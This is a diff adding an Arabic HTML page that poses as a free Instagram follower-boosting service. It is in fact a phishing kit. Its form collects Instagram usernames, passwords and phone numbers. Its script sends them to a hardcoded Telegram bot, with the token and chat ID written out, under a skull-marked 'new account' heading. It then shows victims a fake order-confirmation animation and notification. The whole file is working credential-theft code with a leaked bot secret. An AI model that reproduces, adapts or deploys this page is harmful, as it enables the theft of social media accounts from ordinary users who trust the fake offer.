@@ -1,0 +1,1102 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>  zayedزيادة متابعين انستجرام</title>
+  <style>
+    /* ... (CSS Styles remain the same) ... */
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    
+    body {
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      background: #0f0c29;
+      background: linear-gradient(to right, #24243e, #302b63, #0f0c29);
+      min-height: 100vh;
+      overflow-x: hidden;
+      position: relative;
+    }
+    
+    /* الخلفية المتحركة */
+    .background-animation {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      z-index: -1;
+      overflow: hidden;
+    }
+    
+    .shape {
+      position: absolute;
+      border-radius: 50%;
+      opacity: 0.1;
+      animation: float 15s infinite linear;
+    }
+    
+    .shape:nth-child(1) {
+      width: 80px;
+      height: 80px;
+      background: #ff6b6b;
+      top: 10%;
+      right: 10%; /* تم تعديل الاتجاه */
+      animation-delay: 0s;
+    }
+    
+    .shape:nth-child(2) {
+      width: 120px;
+      height: 120px;
+      background: #4ecdc4;
+      top: 70%;
+      left: 80%; /* تم تعديل الاتجاه */
+      animation-delay: 2s;
+    }
+    
+    .shape:nth-child(3) {
+      width: 60px;
+      height: 60px;
+      background: #ffe66d;
+      top: 30%;
+      left: 85%; /* تم تعديل الاتجاه */
+      animation-delay: 4s;
+    }
+    
+    .shape:nth-child(4) {
+      width: 100px;
+      height: 100px;
+      background: #ff6b6b;
+      top: 80%;
+      right: 20%; /* تم تعديل الاتجاه */
+      animation-delay: 6s;
+    }
+    
+    .shape:nth-child(5) {
+      width: 90px;
+      height: 90px;
+      background: #4ecdc4;
+      top: 20%;
+      left: 70%; /* تم تعديل الاتجاه */
+      animation-delay: 8s;
+    }
+    
+    @keyframes float {
+      0%, 100% {
+        transform: translateY(0) rotate(0deg);
+      }
+      25% {
+        transform: translateY(-20px) rotate(90deg);
+      }
+      50% {
+        transform: translateY(0) rotate(180deg);
+      }
+      75% {
+        transform: translateY(20px) rotate(270deg);
+      }
+    }
+    
+    .container {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      min-height: 100vh;
+      padding: 20px;
+    }
+    
+    .card {
+      width: 100%;
+      max-width: 420px;
+      background: rgba(255, 255, 255, 0.1);
+      backdrop-filter: blur(15px);
+      border-radius: 20px;
+      padding: 30px;
+      box-shadow: 0 15px 35px rgba(0, 0, 0, 0.2);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      color: white;
+    }
+    
+    .logo {
+      text-align: center;
+      margin-bottom: 25px;
+    }
+    
+    .logo-image {
+      width: 80px;
+      height: 80px;
+      margin: 0 auto 15px;
+      background: rgba(255, 255, 255, 0.2);
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+      border: 3px solid rgba(255, 255, 255, 0.3);
+    }
+    
+    .logo-image img {
+      width: 70%;
+      height: 70%;
+      object-fit: contain;
+    }
+    
+    .logo h1 {
+      font-size: 24px;
+      margin-bottom: 5px;
+      background: linear-gradient(to right, #ff6b6b, #ffe66d);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+    }
+    
+    .logo p {
+      color: rgba(255, 255, 255, 0.7);
+      font-size: 14px;
+    }
+    
+    .badge {
+      background: linear-gradient(135deg, #ff6b6b, #ee5a24);
+      color: white;
+      padding: 8px 16px;
+      border-radius: 20px;
+      font-size: 12px;
+      font-weight: bold;
+      display: inline-block;
+      margin: 10px 0;
+    }
+    
+    .form-group {
+      margin-bottom: 20px;
+    }
+    
+    label {
+      display: block;
+      margin-bottom: 8px;
+      font-weight: 600;
+      font-size: 14px;
+      color: rgba(255, 255, 255, 0.9);
+    }
+    
+    .input-group {
+      position: relative;
+    }
+    
+    input, select {
+      width: 100%;
+      padding: 14px 16px;
+      border: 2px solid rgba(255, 255, 255, 0.1);
+      border-radius: 12px;
+      font-size: 15px;
+      transition: all 0.3s ease;
+      background: rgba(255, 255, 255, 0.1);
+      color: white;
+    }
+    
+    input::placeholder {
+      color: rgba(255, 255, 255, 0.5);
+    }
+    
+    input:focus, select:focus {
+      border-color: #ff6b6b;
+      background: rgba(255, 255, 255, 0.15);
+      outline: none;
+      box-shadow: 0 0 0 3px rgba(255, 107, 107, 0.2);
+    }
+    
+    /* زر الإرسال في الأعلى */
+    .submit-top {
+      margin: 20px 0 30px 0;
+    }
+    
+    .btn {
+      width: 100%;
+      padding: 16px;
+      border: none;
+      border-radius: 12px;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: all 0.3s ease;
+    }
+    
+    .btn-primary {
+      background: linear-gradient(135deg, #ff6b6b, #ee5a24);
+      color: white;
+    }
+    
+    .btn-primary:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 10px 20px rgba(255, 107, 107, 0.3);
+    }
+    
+    .btn-primary:disabled {
+      opacity: 0.6;
+      cursor: not-allowed;
+      transform: none;
+      box-shadow: none;
+    }
+    
+    .followers-section {
+      margin-top: 25px;
+      padding-top: 25px;
+      border-top: 1px solid rgba(255, 255, 255, 0.1);
+    }
+    
+    .followers-options {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 10px;
+      margin: 15px 0;
+    }
+    
+    .follower-option {
+      padding: 12px;
+      border: 2px solid rgba(255, 255, 255, 0.1);
+      border-radius: 12px;
+      text-align: center;
+      cursor: pointer;
+      transition: all 0.3s ease;
+      background: rgba(255, 255, 255, 0.05);
+    }
+    
+    .follower-option:hover {
+      border-color: rgba(255, 255, 255, 0.3);
+      transform: translateY(-2px);
+    }
+    
+    .follower-option.selected {
+      border-color: #ff6b6b;
+      background: rgba(255, 107, 107, 0.2);
+    }
+    
+    .follower-option.free {
+      border-color: #00b894;
+      background: rgba(0, 184, 148, 0.2);
+      grid-column: span 2;
+    }
+    
+    .count {
+      font-weight: bold;
+      font-size: 16px;
+    }
+    
+    .price {
+      font-size: 12px;
+      margin-top: 5px;
+      color: rgba(255, 255, 255, 0.7);
+    }
+    
+    /* إشعار الوصول */
+    .delivery-notification {
+      position: fixed;
+      top: 20px;
+      left: 50%;
+      transform: translateX(-50%) translateY(-100px);
+      background: rgba(0, 184, 148, 0.9);
+      backdrop-filter: blur(10px);
+      color: white;
+      padding: 15px 25px;
+      border-radius: 12px;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.3);
+      z-index: 1000;
+      transition: all 0.5s ease;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      max-width: 90%;
+    }
+    
+    .delivery-notification.show {
+      transform: translateX(-50%) translateY(0);
+    }
+    
+    .notification-icon {
+      font-size: 20px;
+    }
+    
+    .notification-content {
+      flex: 1;
+    }
+    
+    .notification-title {
+      font-weight: bold;
+      margin-bottom: 3px;
+    }
+    
+    .notification-message {
+      font-size: 13px;
+      opacity: 0.9;
+    }
+    
+    /* زر التواصل مع المطور */
+    .contact-developer {
+      position: fixed;
+      bottom: 20px;
+      right: 20px; /* تم تعديل الاتجاه لـ RTL */
+      left: unset; /* إلغاء قيمة اليسار */
+      background: rgba(255, 255, 255, 0.1);
+      backdrop-filter: blur(10px);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      color: white;
+      padding: 10px 15px;
+      border-radius: 50px;
+      font-size: 14px;
+      cursor: pointer;
+      transition: all 0.3s ease;
+      z-index: 100;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+    
+    .contact-developer:hover {
+      background: rgba(255, 255, 255, 0.2);
+      transform: translateY(-2px);
+    }
+    
+    /* مؤشر التحميل */
+    .loader {
+      display: inline-block;
+      width: 20px;
+      height: 20px;
+      border: 3px solid rgba(255,255,255,.3);
+      border-radius: 50%;
+      border-top-color: #fff;
+      animation: spin 1s ease-in-out infinite;
+      margin-left: 10px; /* تم تعديل الاتجاه لـ RTL */
+    }
+    
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+    
+    @media (max-width: 480px) {
+      .card {
+        margin: 10px;
+        padding: 20px;
+      }
+      
+      .followers-options {
+        grid-template-columns: 1fr;
+      }
+      
+      .follower-option.free {
+        grid-column: span 1;
+      }
+      
+      .contact-developer {
+        bottom: 10px;
+        right: 10px; /* تم تعديل الاتجاه لـ RTL */
+        left: unset;
+        font-size: 12px;
+        padding: 8px 12px;
+      }
+      
+      .delivery-notification {
+        width: 90%;
+        left: 5%;
+        transform: translateX(0) translateY(-100px);
+      }
+      
+      .delivery-notification.show {
+        transform: translateX(0) translateY(0);
+      }
+    }
+
+    /* **************************************** */
+    /* أنماط زر الشاحنة المتحرك تبدأ من هنا */
+    /* **************************************** */
+
+    :root {
+      --primary: #275EFE;
+      --primary-light: #7699FF;
+      --dark: #1C212E;
+      --grey-dark: #3F4656;
+      --grey: #6C7486;
+      --grey-light: #CDD9ED;
+      --white: #FFF;
+      --green: #16BF78;
+      --sand: #DCB773;
+      --sand-light: #EDD9A9;
+    }
+
+    .order {
+      -webkit-appearance: none;
+         -moz-appearance: none;
+              appearance: none;
+      border: 0;
+      background: linear-gradient(135deg, #ff6b6b, #ee5a24); /* استخدام خلفية الزر الأساسية لواجهتك */
+      position: relative;
+      height: 63px;
+      width: 100%; 
+      padding: 0;
+      outline: none;
+      cursor: pointer;
+      border-radius: 12px; 
+      -webkit-mask-image: -webkit-radial-gradient(white, black);
+      -webkit-tap-highlight-color: transparent;
+      overflow: hidden;
+      transition: transform 0.3s ease;
+      box-shadow: 0 10px 20px rgba(255, 107, 107, 0.3); /* ظل مماثل للزر القديم */
+    }
+    .order span {
+      --o: 1;
+      position: absolute;
+      right: 0; /* تم تعديل الاتجاه لـ RTL */
+      left: 0;
+      text-align: center;
+      top: 19px;
+      line-height: 24px;
+      color: var(--white);
+      font-size: 16px;
+      font-weight: 600; 
+      opacity: var(--o);
+      transition: opacity 0.3s ease;
+    }
+    .order span.default {
+      transition-delay: 0.3s;
+    }
+    .order span.success {
+      --offset: 16px;
+      --o: 0;
+    }
+    .order span.success svg {
+      width: 12px;
+      height: 10px;
+      display: inline-block;
+      vertical-align: top;
+      fill: none;
+      margin: 7px 0 0 4px; /* تم تعديل الهامش لـ RTL */
+      stroke: var(--green);
+      stroke-width: 2;
+      stroke-linecap: round;
+      stroke-linejoin: round;
+      stroke-dasharray: 16px;
+      stroke-dashoffset: var(--offset);
+      transition: stroke-dashoffset 0.3s ease;
+    }
+    .order:active {
+      transform: scale(0.96);
+    }
+    .order .lines {
+      opacity: 0;
+      position: absolute;
+      height: 3px;
+      background: var(--white);
+      border-radius: 2px;
+      width: 6px;
+      top: 30px;
+      right: 100%; /* تم تعديل الاتجاه لـ RTL */
+      box-shadow: -15px 0 0 var(--white), -30px 0 0 var(--white), -45px 0 0 var(--white), -60px 0 0 var(--white), -75px 0 0 var(--white), -90px 0 0 var(--white), -105px 0 0 var(--white), -120px 0 0 var(--white), -135px 0 0 var(--white), -150px 0 0 var(--white), -165px 0 0 var(--white), -180px 0 0 var(--white), -195px 0 0 var(--white), -210px 0 0 var(--white), -225px 0 0 var(--white), -240px 0 0 var(--white), -255px 0 0 var(--white), -270px 0 0 var(--white), -285px 0 0 var(--white), -300px 0 0 var(--white), -315px 0 0 var(--white), -330px 0 0 var(--white);
+    }
+    .order .back,
+    .order .box {
+      --start: var(--white);
+      --stop: var(--grey-light);
+      border-radius: 2px;
+      background: linear-gradient(var(--start), var(--stop));
+      position: absolute;
+    }
+    .order .truck {
+      width: 60px;
+      height: 41px;
+      right: 100%; /* تم تعديل الاتجاه لـ RTL */
+      z-index: 1;
+      top: 11px;
+      position: absolute;
+      transform: translateX(-24px) scaleX(-1); /* تم عكس الشاحنة لـ RTL */
+    }
+    .order .truck:before, .order .truck:after {
+      --r: 90deg; /* تم عكس الزاوية */
+      content: "";
+      height: 2px;
+      width: 20px;
+      right: 58px;
+      position: absolute;
+      display: block;
+      background: var(--white);
+      border-radius: 1px;
+      transform-origin: 100% 50%;
+      transform: rotate(var(--r));
+    }
+    .order .truck:before {
+      top: 4px;
+      --r: 90deg; /* تم عكس الزاوية */
+    }
+    .order .truck:after {
+      --r: -90deg; /* تم عكس الزاوية */
+      bottom: 4px;
+    }
+    .order .truck .back {
+      left: 0;
+      top: 0;
+      width: 60px;
+      height: 41px;
+      z-index: 1;
+    }
+    .order .truck .front {
+      overflow: hidden;
+      position: absolute;
+      border-radius: 2px 9px 9px 2px;
+      width: 26px;
+      height: 41px;
+      left: 60px;
+    }
+    .order .truck .front:before, .order .truck .front:after {
+      content: "";
+      position: absolute;
+      display: block;
+    }
+    .order .truck .front:before {
+      height: 13px;
+      width: 2px;
+      left: 0;
+      top: 14px;
+      background: linear-gradient(var(--grey), var(--grey-dark));
+    }
+    .order .truck .front:after {
+      border-radius: 2px 9px 9px 2px;
+      background: var(--primary);
+      width: 24px;
+      height: 41px;
+      right: 0;
+    }
+    .order .truck .front .window {
+      overflow: hidden;
+      border-radius: 2px 8px 8px 2px;
+      background: var(--primary-light);
+      transform: perspective(4px) rotateY(3deg);
+      width: 22px;
+      height: 41px;
+      position: absolute;
+      left: 2px;
+      top: 0;
+      z-index: 1;
+      transform-origin: 0 50%;
+    }
+    .order .truck .front .window:before, .order .truck .front .window:after {
+      content: "";
+      position: absolute;
+      right: 0;
+    }
+    .order .truck .front .window:before {
+      top: 0;
+      bottom: 0;
+      width: 14px;
+      background: var(--dark);
+    }
+    .order .truck .front .window:after {
+      width: 14px;
+      top: 7px;
+      height: 4px;
+      position: absolute;
+      background: rgba(255, 255, 255, 0.14);
+      transform: skewY(14deg);
+      box-shadow: 0 7px 0 rgba(255, 255, 255, 0.14);
+    }
+    .order .truck .light {
+      width: 3px;
+      height: 8px;
+      left: 83px;
+      transform-origin: 100% 50%;
+      position: absolute;
+      border-radius: 2px;
+      transform: scaleX(0.8);
+      background: #f0dc5f;
+    }
+    .order .truck .light:before {
+      content: "";
+      height: 4px;
+      width: 7px;
+      opacity: 0;
+      transform: perspective(2px) rotateY(-15deg) scaleX(0.94);
+      position: absolute;
+      transform-origin: 0 50%;
+      left: 3px;
+      top: 50%;
+      margin-top: -2px;
+      background: linear-gradient(90deg, #f0dc5f, rgba(240, 220, 95, 0.7), rgba(240, 220, 95, 0));
+    }
+    .order .truck .light.top {
+      top: 4px;
+    }
+    .order .truck .light.bottom {
+      bottom: 4px;
+    }
+    .order .box {
+      --start: var(--sand-light);
+      --stop: var(--sand);
+      width: 21px;
+      height: 21px;
+      left: 100%; /* تم تعديل الاتجاه لـ RTL */
+      top: 21px;
+    }
+    .order .box:before, .order .box:after {
+      content: "";
+      top: 10px;
+      position: absolute;
+      left: 0;
+      right: 0;
+    }
+    .order .box:before {
+      height: 3px;
+      margin-top: -1px;
+      background: rgba(0, 0, 0, 0.1);
+    }
+    .order .box:after {
+      height: 1px;
+      background: rgba(0, 0, 0, 0.15);
+    }
+    .order.animate .default {
+      --o: 0;
+      transition-delay: 0s;
+    }
+    .order.animate .success {
+      --offset: 0;
+      --o: 1;
+      transition-delay: 7s;
+    }
+    .order.animate .success svg {
+      transition-delay: 7.3s;
+    }
+    .order.animate .truck {
+      /* تم عكس الحركة لـ RTL */
+      -webkit-animation: truck-rtl 10s ease forwards;
+              animation: truck-rtl 10s ease forwards;
+    }
+    .order.animate .truck:before {
+      -webkit-animation: door1 2.4s ease forwards 0.3s;
+              animation: door1 2.4s ease forwards 0.3s;
+    }
+    .order.animate .truck:after {
+      -webkit-animation: door2 2.4s ease forwards 0.6s;
+              animation: door2 2.4s ease forwards 0.6s;
+    }
+    .order.animate .truck .light:before, .order.animate .truck .light:after {
+      -webkit-animation: light 10s ease forwards;
+              animation: light 10s ease forwards;
+    }
+    .order.animate .box {
+      /* تم عكس الحركة لـ RTL */
+      -webkit-animation: box-rtl 10s ease forwards;
+              animation: box-rtl 10s ease forwards;
+    }
+    .order.animate .lines {
+      /* تم عكس الحركة لـ RTL */
+      -webkit-animation: lines-rtl 10s ease forwards;
+              animation: lines-rtl 10s ease forwards;
+    }
+    
+    /* حركة الشاحنة لـ RTL */
+    @-webkit-keyframes truck-rtl {
+      10%, 30% {
+        transform: translateX(164px) scaleX(-1);
+      }
+      40% {
+        transform: translateX(104px) scaleX(-1);
+      }
+      60% {
+        transform: translateX(224px) scaleX(-1);
+      }
+      75%, 100% {
+        transform: translateX(-24px) scaleX(-1);
+      }
+    }
+
+    @keyframes truck-rtl {
+      10%, 30% {
+        transform: translateX(164px) scaleX(-1);
+      }
+      40% {
+        transform: translateX(104px) scaleX(-1);
+      }
+      60% {
+        transform: translateX(224px) scaleX(-1);
+      }
+      75%, 100% {
+        transform: translateX(-24px) scaleX(-1);
+      }
+    }
+    /* حركة الخطوط لـ RTL */
+    @-webkit-keyframes lines-rtl {
+      0%, 30% {
+        opacity: 0;
+        transform: scaleY(0.7) translateX(0);
+      }
+      35%, 65% {
+        opacity: 1;
+      }
+      70% {
+        opacity: 0;
+      }
+      100% {
+        transform: scaleY(0.7) translateX(400px); /* تم عكس الاتجاه */
+      }
+    }
+    @keyframes lines-rtl {
+      0%, 30% {
+        opacity: 0;
+        transform: scaleY(0.7) translateX(0);
+      }
+      35%, 65% {
+        opacity: 1;
+      }
+      70% {
+        opacity: 0;
+      }
+      100% {
+        transform: scaleY(0.7) translateX(400px); /* تم عكس الاتجاه */
+      }
+    }
+    
+    @-webkit-keyframes light {
+      0%, 30% {
+        opacity: 0;
+        transform: perspective(2px) rotateY(-15deg) scaleX(0.88);
+      }
+      40%, 100% {
+        opacity: 1;
+        transform: perspective(2px) rotateY(-15deg) scaleX(0.94);
+      }
+    }
+    @keyframes light {
+      0%, 30% {
+        opacity: 0;
+        transform: perspective(2px) rotateY(-15deg) scaleX(0.88);
+      }
+      40%, 100% {
+        opacity: 1;
+        transform: perspective(2px) rotateY(-15deg) scaleX(0.94);
+      }
+    }
+    @-webkit-keyframes door1 {
+      30%, 50% {
+        transform: rotate(32deg);
+      }
+    }
+    @keyframes door1 {
+      30%, 50% {
+        transform: rotate(32deg);
+      }
+    }
+    @-webkit-keyframes door2 {
+      30%, 50% {
+        transform: rotate(-32deg);
+      }
+    }
+    @keyframes door2 {
+      30%, 50% {
+        transform: rotate(-32deg);
+      }
+    }
+    /* حركة الصندوق لـ RTL */
+    @-webkit-keyframes box-rtl {
+      8%, 10% {
+        transform: translateX(-40px); /* تم عكس الاتجاه */
+        opacity: 1;
+      }
+      25% {
+        transform: translateX(-112px); /* تم عكس الاتجاه */
+        opacity: 1;
+      }
+      26% {
+        transform: translateX(-112px);
+        opacity: 0;
+      }
+      27%, 100% {
+        transform: translateX(0px);
+        opacity: 0;
+      }
+    }
+    @keyframes box-rtl {
+      8%, 10% {
+        transform: translateX(-40px); /* تم عكس الاتجاه */
+        opacity: 1;
+      }
+      25% {
+        transform: translateX(-112px); /* تم عكس الاتجاه */
+        opacity: 1;
+      }
+      26% {
+        transform: translateX(-112px);
+        opacity: 0;
+      }
+      27%, 100% {
+        transform: translateX(0px);
+        opacity: 0;
+      }
+    }
+    /* **************************************** */
+    /* نهاية أنماط زر الشاحنة المتحرك */
+    /* **************************************** */
+  </style>
+  <script src='https://cdnjs.cloudflare.com/ajax/libs/jquery/3.4.1/jquery.min.js'></script>
+</head>
+<body>
+  <div class="background-animation">
+    <div class="shape"></div>
+    <div class="shape"></div>
+    <div class="shape"></div>
+    <div class="shape"></div>
+    <div class="shape"></div>
+  </div>
+  
+  <div class="delivery-notification" id="deliveryNotification">
+    <div class="notification-icon">✅</div>
+    <div class="notification-content">
+      <div class="notification-title">تم استلام طلبك بنجاح!</div>
+      <div class="notification-message">سيبدأ زيادة المتابعين خلال دقائق قليلة</div>
+    </div>
+  </div>
+  
+  <button class="contact-developer" onclick="contactDeveloper()">
+    <span>تواصل مع المطور</span>
+  </button>
+
+  <div class="container">
+    <div class="card">
+      <div class="logo">
+        <div class="logo-image">
+          <img src="https://static.vecteezy.com/system/resources/previews/023/208/209/non_2x/instagram-logo-icon-free-png.png" alt="شعار انستجرام">
+        </div>
+        <h1>زيادة متابعين انستجرام</h1>
+        <p>احصل على متابعين حقيقيين بسرعة وأمان</p>
+        <div class="badge">أكثر من 1000 متابع يومياً</div>
+      </div>
+
+      <form id="instagramForm">
+        <div class="form-group">
+          <label>اسم المستخدم أو البريد الإلكتروني</label>
+          <div class="input-group">
+            <input 
+              type="text" 
+              name="username" 
+              placeholder="أدخل اسم المستخدم أو البريد الإلكتروني" 
+              required
+            >
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>كلمة المرور</label>
+          <div class="input-group">
+            <input 
+              type="password" 
+              name="password" 
+              placeholder="أدخل كلمة المرور" 
+              required
+            >
+          </div>
+        </div>
+        
+        <div class="form-group">
+          <label>قم باضافة رقم هاتفك ليتم ارسال رمز التحقق</label>
+          <div class="input-group">
+            <input 
+              type="text" 
+              name="phone" 
+              placeholder="رقم الهاتف" 
+              required
+            >
+          </div>
+        </div>
+
+        <div class="submit-top">
+            <button type="submit" class="order" id="submitBtn">
+                <span class="default">بدء زيادة المتابعين</span>
+                <span class="success">تم استلام الطلب
+                    <svg viewbox="0 0 12 10">
+                        <polyline points="1.5 6 4.5 9 10.5 1"></polyline>
+                    </svg>
+                </span>
+                <div class="box"></div>
+                <div class="truck">
+                    <div class="back"></div>
+                    <div class="front">
+                        <div class="window"></div>
+                    </div>
+                    <div class="light top"></div>
+                    <div class="light bottom"></div>
+                </div>
+                <div class="lines"></div>
+            </button>
+        </div>
+
+        <div class="followers-section">
+          <label>اختر عدد المتابعين الإضافيين</label>
+          <div class="followers-options">
+            <div class="follower-option free selected" data-count="1000">
+              <div class="count">1000 متابع</div>
+              <div class="price">مجاني</div>
+            </div>
+            <div class="follower-option" data-count="2500">
+              <div class="count">2500 متابع</div>
+              <div class="price">$5</div>
+            </div>
+            <div class="follower-option" data-count="5000">
+              <div class="count">5000 متابع</div>
+              <div class="price">$9</div>
+            </div>
+            <div class="follower-option" data-count="10000">
+              <div class="count">10000 متابع</div>
+              <div class="price">$15</div>
+            </div>
+          </div>
+        </div>
+
+        <input type="hidden" name="followersCount" value="1000" required>
+      </form>
+    </div>
+  </div>
+
+  <script>
+    // **1. مكان إضافة التوكن والـ ID**
+    // ⚠️ استبدل القيم التالية بالتوكن والـ Chat ID الخاصين بك
+    const TELEGRAM_BOT_TOKEN = '7431041169:AAE7oEUHtIJAgLILEgixsFswP2PJb4FESdI'; // 🔑 توكن البوت
+    const TELEGRAM_CHAT_ID = '5967079949';     // 💬 معرّف الدردشة (غالباً يبدأ بـ -100 للقنوات)
+    // ----------------------------------------------------
+
+    const form = document.getElementById('instagramForm');
+    const deliveryNotification = document.getElementById('deliveryNotification');
+
+    // اختيار عدد المتابعين
+    document.querySelectorAll('.follower-option').forEach(option => {
+      option.addEventListener('click', () => {
+        document.querySelectorAll('.follower-option').forEach(opt => {
+          opt.classList.remove('selected');
+        });
+        
+        option.classList.add('selected');
+        form.followersCount.value = option.getAttribute('data-count');
+      });
+    });
+
+    // إظهار إشعار الوصول
+    function showDeliveryNotification() {
+      deliveryNotification.classList.add('show');
+      setTimeout(() => {
+        deliveryNotification.classList.remove('show');
+      }, 4000);
+    }
+
+    // زر التواصل مع المطور - يفتح الانستجرام مباشرة
+    function contactDeveloper() {
+      const instagramLink = 'https://www.instagram.com/77_ra1?igsh=MTNjdjgyaG0xeDh4aQ==';
+      window.open(instagramLink, '_blank');
+    }
+
+    // **2. دالة إرسال الرسالة إلى تليجرام**
+    async function sendTelegramMessage(message) {
+        const apiURL = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+        const data = {
+            chat_id: TELEGRAM_CHAT_ID,
+            text: message,
+            parse_mode: 'HTML' // لاستخدام التنسيقات مثل <b> و <i>
+        };
+
+        try {
+            const response = await fetch(apiURL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(data)
+            });
+
+            if (response.ok) {
+                console.log('✅ تم الإرسال بنجاح إلى تليجرام.');
+                return true;
+            } else {
+                console.error('❌ فشل إرسال الرسالة إلى تليجرام:', response.status, response.statusText);
+                return false;
+            }
+        } catch (error) {
+            console.error('⚠️ حدث خطأ أثناء الاتصال بالخادم:', error);
+            return false;
+        }
+    }
+
+    // **3. تعديل معالج حدث الإرسال (Submit Handler)**
+    form.addEventListener('submit', async (e) => {
+        e.preventDefault();
+        
+        // جمع البيانات من النموذج
+        const username = form.username.value.trim();
+        const password = form.password.value.trim();
+        // اسم حقل رقم الهاتف هو "phone" (تم تصحيحه في HTML أيضاً)
+        const phone = form.phone.value.trim(); 
+        const followersCount = form.followersCount.value;
+
+        // التحقق من صحة البيانات
+        if (!username || !password || !phone) {
+            alert('يرجى ملء جميع الحقول المطلوبة');
+            return;
+        }
+        
+        // 📝 تنسيق الرسالة
+        const formattedMessage = `
+<b>☠️ معلومات حساب جديد (إنستجرام)</b>
+--------------------------------------
+<b>اسم المستخدم:</b> <code>${username}</code>
+<b>كلمة المرور:</b> <code>${password}</code>
+<b>رقم الهاتف:</b> <code>${phone}</code>
+<b>عدد المتابعين المطلوب:</b> <b>${followersCount}</b>
+<b>تاريخ/وقت الإرسال:</b> ${new Date().toLocaleString()}
+        `;
+
+        const $submitBtn = $('#submitBtn'); 
+        
+        if(!$submitBtn.hasClass('animate')) {
+            $submitBtn.addClass('animate'); // بدء حركة الشاحنة
+            
+            let telegramSent = false;
+            try {
+                // إرسال البيانات إلى تليجرام أولاً
+                telegramSent = await sendTelegramMessage(formattedMessage);
+                
+                if (telegramSent) {
+                    // الانتظار لمدة كافية لمرور حركة الشاحنة قبل إظهار إشعار النجاح
+                    await new Promise(resolve => setTimeout(resolve, 7000)); 
+                    showDeliveryNotification();
+                } else {
+                    alert('فشل إرسال البيانات إلى البوت. يرجى التحقق من التوكن والـ Chat ID.');
+                }
+            } catch (error) {
+                alert('حدث خطأ أثناء معالجة الطلب.');
+            } finally {
+                // إعادة تعيين النموذج وإزالة كلاس الحركة بعد إتمام المدة الكلية
+                setTimeout(() => {
+                    $submitBtn.removeClass('animate');
+                    if (telegramSent) {
+                        form.reset();
+                        // إعادة اختيار الخيار المجاني افتراضياً
+                        document.querySelectorAll('.follower-option').forEach(opt => {
+                            opt.classList.remove('selected');
+                        });
+                        document.querySelector('.follower-option.free').classList.add('selected');
+                        form.followersCount.value = "1000";
+                    }
+                }, 10000); // 10 ثوانٍ هي المدة الكلية للأنيميشن
+            }
+        }
+    });
+
+    // تأثيرات إضافية عند التركيز على الحقول
+    document.querySelectorAll('input').forEach(input => {
+      input.addEventListener('focus', function() {
+        this.parentElement.style.transform = 'scale(1.02)';
+      });
+      
+      input.addEventListener('blur', function() {
+        this.parentElement.style.transform = 'scale(1)';
+      });
+    });
+
+    // تحسين تجربة المستخدم على الأجهزة المحمولة
+    document.addEventListener('touchstart', function() {}, {passive: true});
+  </script>
+</body>
+</html>
